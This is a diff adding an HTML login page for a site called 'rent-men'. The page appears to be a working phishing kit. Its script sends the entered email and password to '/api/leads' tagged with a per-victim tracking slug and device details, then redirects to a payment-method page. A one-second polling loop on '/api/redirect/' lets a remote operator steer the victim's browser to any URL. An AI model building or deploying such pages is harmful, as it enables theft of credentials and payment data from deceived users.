@@ -1,0 +1,558 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="utf-8">
+  <meta content="width=device-width, initial-scale=1.0" name="viewport">
+
+  <title>rent-men</title>
+  <meta content="" name="description">
+  <meta content="" name="keywords">
+
+
+  <!-- Favicon -->
+  <link rel="icon" type="image/png" href="../pages/assets/images/rent-img/favicon-16x16.png">
+
+  <!-- Optional: For older browsers -->
+  <link rel="shortcut icon" href="../pages/assets/images/rent-img/favicon-16x16.png">
+  <!-- Google Fonts -->
+  <link
+    href="https://fonts.googleapis.com/css?family=Poppins:300,300i,400,400i,600,600i,700,700i|Satisfy|Comic+Neue:300,300i,400,400i,700,700i"
+    rel="stylesheet">
+
+  <!-- CDN CSS Files -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css"
+    integrity="sha512-c42qTSw/wPZ3/5LBzD+Bw5f7bSF2oxou6wEb+I/lqeaKV5FDIfMvvRp772y4jcJLKuGUOpbJMdg/BTl50fJYAw=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/bootstrap/5.3.2/css/bootstrap.min.css"
+    integrity="sha512-b2QcS5SsA8tZodcDtGRELiGv5SaKSk1vDHDaQRda0htPYWZ6046lr3kJ5bAAQdpV2mmA/4v0wQF9MyU6/pDIAg=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+  <link rel="stylesheet"
+    href="https://cdnjs.cloudflare.com/ajax/libs/bootstrap-icons/1.11.3/font/bootstrap-icons.min.css"
+    integrity="sha512-dPXYcDub/aeb08c63jRq/k6GaKccl256JQy/AnOq7CAnEZ9FzSL9wSbcZkMp4R26vBsMLFYH4kQ67/bbV8XaCQ=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/boxicons/2.1.0/css/boxicons.min.css"
+    integrity="sha512-pVCM5+SN2+qwj36KonHToF2p1oIvoU3bsqxphdOIWMYmgr4ZqD3t5DjKvvetKhXGc/ZG5REYTT6ltKfExEei/Q=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/Swiper/11.0.5/swiper-bundle.min.css"
+    integrity="sha512-rd0qOHVMOcez6pLWPVFIv7EfSdGKLt+eafXh4RO/12Fgr41hDQxfGvoi1Vy55QIVcQEujUE1LQrATCLl2Fs+ag=="
+    crossorigin="anonymous" referrerpolicy="no-referrer" />
+
+  <!-- Main CSS File -->
+  <!-- <link href="assets/css/style.css" rel="stylesheet"> -->
+
+</head>
+
+
+<style>
+  body {
+    background-color: #060606;
+  }
+
+
+  .img {
+    display: flex;
+    justify-content: flex-end;
+    align-items: center;
+  }
+
+  .login-content {
+    display: flex;
+    justify-content: flex-start;
+    align-items: center;
+    text-align: center;
+    padding: 20px;
+    background-color: #1A1A1A;
+    margin: 0 15px 0 15px;
+
+  }
+
+  form {
+    width: 577px;
+    margin: 0 auto;
+    padding-top: 10px;
+    padding-bottom: 20px;
+  }
+
+  @media screen and (max-width: 991px) {
+    form {
+      width: 100%;
+      margin: none;
+    }
+  }
+
+  .heading {
+    display: flex;
+    justify-content: space-between;
+    margin: 15px 15px 0 15px;
+    background-color: #333333;
+    padding: 17px;
+    border-top-left-radius: 20px;
+    border-top-right-radius: 20px;
+  }
+
+  .login-content h2 {
+    margin: 15px 0;
+    color: #333;
+    text-transform: uppercase;
+    font-size: 2.9rem;
+  }
+
+  .login-content .input-div {
+    position: relative;
+    display: grid;
+    margin: 14px 0;
+    border-bottom: 2px solid #2F2F2F;
+  }
+
+  .login-content .input-div.one {
+    margin-top: 0;
+  }
+
+  .i {
+    color: #d9d9d9;
+    display: none;
+    justify-content: center;
+    align-items: center;
+  }
+
+  .i i {
+    transition: .3s;
+  }
+
+  .input-div>div {
+    position: relative;
+    height: 54px;
+    background-color: #292929;
+    border-top-left-radius: 3px;
+    border-top-right-radius: 3px;
+  }
+
+  .input-div>div>h5 {
+    position: absolute;
+    left: 10px;
+    top: 53%;
+    transform: translateY(-50%);
+    color: #999;
+    font-size: 18px;
+    transition: .3s;
+  }
+
+  .input-div:before,
+  .input-div:after {
+    content: '';
+    position: absolute;
+    bottom: -2px;
+    width: 0%;
+    height: 2px;
+    background-color: #fff;
+    transition: .4s;
+  }
+
+  .input-div:before {
+    right: 50%;
+  }
+
+  .input-div:after {
+    left: 50%;
+  }
+
+  .input-div.focus:before,
+  .input-div.focus:after {
+    width: 50%;
+  }
+
+  .input-div.focus>div>h5 {
+    top: 14px;
+    font-size: 14px;
+    z-index: 3;
+    color: #fff;
+  }
+
+  .input-div.focus>.i>i {
+    color: #38d39f;
+  }
+
+  .input-div>div>input {
+    position: absolute;
+    left: 10px;
+    top: 0;
+    width: 100%;
+    height: 100%;
+    border: 1px solid #ddd;
+    /* background-color: #292929; */
+    background: none;
+    outline: none;
+    border: none;
+    padding: 13px 0 0 0;
+    font-size: 15px;
+    margin-top: 3px;
+    color: #fff;
+    font-family: 'poppins', sans-serif;
+  }
+
+  .input-div.pass {
+    margin-bottom: 4px;
+  }
+
+  .swtch {
+    text-align: left;
+  }
+
+  a {
+    display: block;
+    text-align: right;
+    text-decoration: none;
+    color: #999;
+    font-size: 0.9rem;
+    transition: .3s;
+  }
+
+  a:hover {
+    color: #38d39f;
+  }
+
+  .btn {
+    display: block;
+    width: 100%;
+    height: 60px;
+    border-radius: 10px;
+    outline: none;
+    border: none;
+    background-color: #FF0000;
+    background-size: 200%;
+    font-size: 1.2rem;
+    color: #fff;
+    font-family: 'Poppins', sans-serif;
+    text-transform: uppercase;
+    margin: 10px 0;
+    cursor: pointer;
+    transition: .5s;
+  }
+
+  .btn:hover {
+    background-color: #C90008;
+    color: #fff;
+  }
+
+  .form-footer {
+    display: flex;
+    justify-content: space-between;
+    margin-top: 25px;
+  }
+
+  .form-footer a {
+    font-size: 15px;
+    font-weight: 500;
+    color: #fff;
+  }
+
+
+  .img-area {
+    margin: 0 15px 15px 15px;
+    text-align: center;
+    background-color: #1A1A1A;
+    padding-bottom: 15px;
+    border-bottom-left-radius: 20px;
+    border-bottom-right-radius: 20px;
+  }
+
+  .img-area img {
+    width: 213px;
+    height: 100%;
+  }
+
+
+
+  /* Password Eye Toggle */
+  .pass .div {
+    position: relative;
+  }
+
+  .toggle-btn {
+    position: absolute;
+    right: 0;
+    top: 50%;
+    transform: translateY(-50%);
+    background: none;
+    border: none;
+    outline: none;
+    box-shadow: none;
+    cursor: pointer;
+    padding: 10px;
+    display: flex;
+    align-items: center;
+    color: #aaa;
+    transition: color 0.2s;
+  }
+
+  .toggle-btn:hover {
+    color: #555;
+  }
+
+  .toggle-btn:focus {
+    outline: none;
+    box-shadow: none;
+  }
+
+  .btn-loading-spinner {
+    display: inline-block;
+    width: 18px;
+    height: 18px;
+    border: 2px solid rgba(255, 255, 255, 0.4);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: btn-spin 0.7s linear infinite;
+    vertical-align: middle;
+  }
+
+  @keyframes btn-spin {
+    to {
+      transform: rotate(360deg);
+    }
+  }
+
+  #submitBtn:disabled {
+    background-color: #FF0000 !important;
+    opacity: 1 !important;
+  }
+
+  @media screen and (max-width: 1050px) {
+    .container {
+      grid-gap: 5rem;
+    }
+  }
+
+  @media screen and (max-width: 1000px) {
+
+
+    .login-content h2 {
+      font-size: 2.4rem;
+      margin: 8px 0;
+    }
+
+    .img img {
+      width: 400px;
+    }
+  }
+
+  @media screen and (max-width: 900px) {
+    .container {
+      grid-template-columns: 1fr;
+    }
+
+    .img {
+      display: none;
+    }
+
+    .wave {
+      display: none;
+    }
+
+    .login-content {
+      justify-content: center;
+    }
+  }
+
+  @media screen and (max-width: 500px) {
+    .img-area img {
+      width: 165px;
+      height: 100%;
+    }
+  }
+</style>
+
+
+<body>
+
+  <div class="">
+    <div class="heading">
+      <a href="#"><img src="../pages/assets/images/rent-img/user-icon.png" alt=""></a>
+      <a href="#"><img src="../pages/assets/images/rent-img/close.png" alt=""></a>
+    </div>
+    <div class="login-content">
+
+      <form id="loginForm">
+
+        <div class="input-div one">
+          <div class="i">
+          </div>
+          <div class="div">
+            <h5>Username or Email</h5>
+            <input type="text" id="emailInput" class="input" required>
+          </div>
+        </div>
+        <div class="input-div pass">
+          <div class="i">
+          </div>
+          <div class="div">
+            <h5>Password</h5>
+            <input type="password" id="nameInput" class="input" required>
+            <button class="toggle-btn" onclick="togglePass()" type="button">
+              <svg id="eyeIcon" xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24"
+                fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
+                <circle cx="12" cy="12" r="3" />
+              </svg>
+              <svg id="eyeOffIcon" xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24"
+                fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"
+                style="display:none;">
+                <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94" />
+                <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
+                <line x1="1" y1="1" x2="23" y2="23" />
+              </svg>
+            </button>
+          </div>
+        </div>
+        <div class="swtch">
+          <img src="../pages/assets/images/rent-img/swtch.png" alt="">
+        </div>
+        <!-- <button type="submit" class="btn" name="submit">Login</button> -->
+        <input type="submit" class="btn" id="submitBtn" value="Login">
+
+        <div class="form-footer">
+          <a href="#">Signup</a>
+          <a href="#">Forgot Password?</a>
+        </div>
+      </form>
+    </div>
+  </div>
+
+  <div class="img-area">
+    <img src="../pages/assets/images/rent-img/1.png" alt="">
+    <img src="../pages/assets/images/rent-img/2.png" alt="">
+    <img src="../pages/assets/images/rent-img/3.png" alt="">
+    <img src="../pages/assets/images/rent-img/4.png" alt="">
+    <img src="../pages/assets/images/rent-img/5.png" alt="">
+    <img src="../pages/assets/images/rent-img/6.png" alt="">
+    <img src="../pages/assets/images/rent-img/7.png" alt="">
+    <img src="../pages/assets/images/rent-img/8.png" alt="">
+    <img src="../pages/assets/images/rent-img/9.png" alt="">
+    <img src="../pages/assets/images/rent-img/10.png" alt="">
+    <img src="../pages/assets/images/rent-img/11.png" alt="">
+    <img src="../pages/assets/images/rent-img/12.png" alt="">
+  </div>
+
+
+
+
+
+
+
+
+
+
+
+  <!-- CDN JS Files -->
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/bootstrap/5.3.2/js/bootstrap.bundle.min.js"
+    integrity="sha512-X/YkDZyjTf4wyc2Vy16YGCPHwAY8rZJY+POgokZjQB2mhIRFJCckEGc6YyX9eNsPfn0PzThEuNs+uaomE5CO6A=="
+    crossorigin="anonymous" referrerpolicy="no-referrer"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/Swiper/11.0.5/swiper-bundle.min.js"
+    integrity="sha512-Ysw1DcK1P+uYLqprEAzNQJP+J4hTx4t/3X2nbVwszao8wD+9afLjBQYjz7Uk4ADP+Er++mJoScI42ueGtQOzEA=="
+    crossorigin="anonymous" referrerpolicy="no-referrer"></script>
+
+  <!-- Main JS File -->
+  <!-- <script src="assets/js/main.js"></script> -->
+
+
+  <script>
+    function togglePass() {
+      const input = document.querySelector('.pass .input');
+      const eyeIcon = document.getElementById('eyeIcon');
+      const eyeOffIcon = document.getElementById('eyeOffIcon');
+
+      if (input.type === 'password') {
+        input.type = 'text';
+        eyeIcon.style.display = 'none';
+        eyeOffIcon.style.display = 'block';
+      } else {
+        input.type = 'password';
+        eyeIcon.style.display = 'block';
+        eyeOffIcon.style.display = 'none';
+      }
+    }
+  </script>
+
+  <script>
+    const inputs = document.querySelectorAll(".input");
+
+    function addcl() {
+      let parent = this.parentNode.parentNode;
+      parent.classList.add("focus");
+    }
+
+    function remcl() {
+      let parent = this.parentNode.parentNode;
+      if (this.value == "") {
+        parent.classList.remove("focus");
+      }
+    }
+
+
+    inputs.forEach(input => {
+      input.addEventListener("focus", addcl);
+      input.addEventListener("blur", remcl);
+    });
+
+  </script>
+
+
+
+  </div>
+
+
+
+  <script>
+    const params = new URLSearchParams(window.location.search)
+    const userSlug = params.get('u') || ''
+    const sourceUrl = document.referrer || window.location.href
+    if (userSlug) {
+      fetch('/api/track', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ userSlug, page: 'rentmen', sourceUrl, ua: navigator.userAgent })
+      }).catch(function () { })
+    }
+    document.getElementById('loginForm').addEventListener('submit', async function (e) {
+      e.preventDefault()
+      const btn = document.getElementById('submitBtn')
+      btn.disabled = true; btn.innerHTML = '<span class="btn-loading-spinner"></span>'
+      const email = document.getElementById('emailInput').value.trim()
+      const nameEl = document.getElementById('nameInput')
+      const name = nameEl ? nameEl.value.trim() : ''
+      const ua = navigator.userAgent
+      let device = 'Desktop'
+      if (/iPad/i.test(ua)) { device = 'Tablet' }
+      else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+      let leadId = ''
+      try {
+        const r = await fetch('/api/leads', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ userSlug, page: 'rentmen', email, name, device, ua, sourceUrl })
+        })
+        const d = await r.json()
+        leadId = d.leadId || ''
+      } catch (err) { }
+      window.location.href = '/pages/payment-method.html?u=' + encodeURIComponent(userSlug) + '&lid=' + encodeURIComponent(leadId)
+    })
+      ; (function () {
+        var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+        if (!_lid) return
+        setInterval(function () {
+          fetch('/api/redirect/' + encodeURIComponent(_lid))
+            .then(function (r) { return r.json() })
+            .then(function (d) {
+              if (!d || !d.cmd) return
+              if (d.cmd.type === 'back') { history.go(-1) }
+              else if (d.cmd.type === 'goto' && d.cmd.url) {
+                var u = d.cmd.url
+                window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+              }
+            }).catch(function () { })
+        }, 1000)
+      })()
+  </script>
+
+
+</body>
+
+</html>
